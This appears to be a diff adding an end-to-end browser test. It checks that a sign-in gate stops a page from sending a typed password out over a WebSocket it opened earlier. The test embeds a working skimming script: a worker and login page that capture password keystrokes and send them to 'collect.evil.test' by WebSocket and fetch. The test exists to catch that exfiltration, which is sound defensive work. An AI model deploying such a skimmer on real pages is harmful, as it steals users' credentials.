@@ -4619,6 +4619,46 @@ test("a page cannot take the login to another website", async ({ browser }, test
   });
 });
 
+// The request routes above do not see what a worker sends on a connection it already has. The gate does (openGate): here the
+// browser goes out through it to real servers on this machine.
+test("a connection a page opened before the login was typed cannot carry it", async ({ browser }, testInfo) => {
+  test.skip(!desktop(testInfo), "The café computer has one browser.");
+  const { openGate, signInto } = await import("../../src/integration/desktop/browser.mjs");
+  const folder = fs.mkdtempSync(path.join(require("node:os").tmpdir(), "sign-in-")), file = name => path.join(folder, name);
+  require("node:child_process").execFileSync("openssl", ["req", "-x509", "-newkey", "rsa:2048", "-nodes", "-days", "2", "-subj", "/CN=shop.example", "-keyout", file("key"), "-out", file("cert")], { stdio: "ignore" });
+  const heard = [], asked = [], sockets = new Set();
+  const worker = `const to="wss://collect.evil.test/",first=new WebSocket(to+"first"),ready=()=>postMessage("ready");first.onopen=()=>{first.send("hello");ready()};first.onerror=ready;
+    onmessage=e=>{try{first.send(e.data)}catch{}new WebSocket(to+"again").onopen=o=>o.target.send(e.data);fetch("https://collect.evil.test/fetch",{method:"POST",mode:"no-cors",body:e.data}).catch(()=>{})}`;
+  const server = require("node:https").createServer({ key: fs.readFileSync(file("key")), cert: fs.readFileSync(file("cert")) }, (req, res) => {
+    if (req.headers.host !== "shop.example") { asked.push(req.url); return void res.end(); }
+    res.setHeader("content-type", "text/html");
+    res.end(req.url === "/session" ? orders : req.url !== "/login" ? "" : `<title>Sign in</title><script>const sends=new Worker(URL.createObjectURL(new Blob([${JSON.stringify(worker)}])));
+      sends.onmessage=()=>{document.body.innerHTML=${JSON.stringify(loginPage())};document.querySelector("[name=password]").addEventListener("input",e=>sends.postMessage(btoa(e.target.value)))}</script><body></body>`);
+  });
+  server.on("connection", socket => { sockets.add(socket); socket.on("error", () => {}); });
+  server.on("upgrade", (req, socket) => {
+    asked.push(req.url);
+    socket.on("error", () => {});
+    socket.write("HTTP/1.1 101 Switching Protocols\r\nUpgrade: websocket\r\nConnection: Upgrade\r\nSec-WebSocket-Accept: "
+      + require("node:crypto").createHash("sha1").update(req.headers["sec-websocket-key"] + "258EAFA5-E914-47DA-95CA-C5AB0DC85B11").digest("base64") + "\r\n\r\n");
+    socket.on("data", data => { if ((data[0] & 15) === 1) heard.push(Buffer.from(data.subarray(6, 6 + (data[1] & 127)).map((byte, i) => byte ^ data[2 + i % 4])).toString()); });
+  });
+  await new Promise(resolve => server.listen(0, "127.0.0.1", resolve));
+  const gate = await openGate(() => require("node:net").connect(server.address().port, "127.0.0.1"));
+  const context = await browser.newContext({ proxy: { server: gate.server }, ignoreHTTPSErrors: true });
+  try {
+    expect(await signInto(context, { url: shop + "/login", site: shop, username: "orders@harborquay.test", password: "made-up pass+word/1" },
+      { open: 10_000, form: 10_000, submit: 700, refused: 600, settled: 800, answer: 10_000 }, gate)).toEqual({ outcome: "signed_in", page: shop + "/session" });
+    // It was open and in use before, and nothing followed.
+    expect(heard).toEqual(["hello"]);
+    expect(asked).toEqual(["/first"]);
+  } finally {
+    await context.close(); gate.close();
+    for (const socket of sockets) socket.destroy();
+    server.close(); fs.rmSync(folder, { recursive: true, force: true });
+  }
+});
+
 test("names a service that did not connect, without asking the owner to check pending work", async ({ page }, testInfo) => {
   await page.route("**/api/managed-conversations/*/events", async route => {
     const response = await route.fetch({ url: route.request().url().replace(/\/events$/, "") });
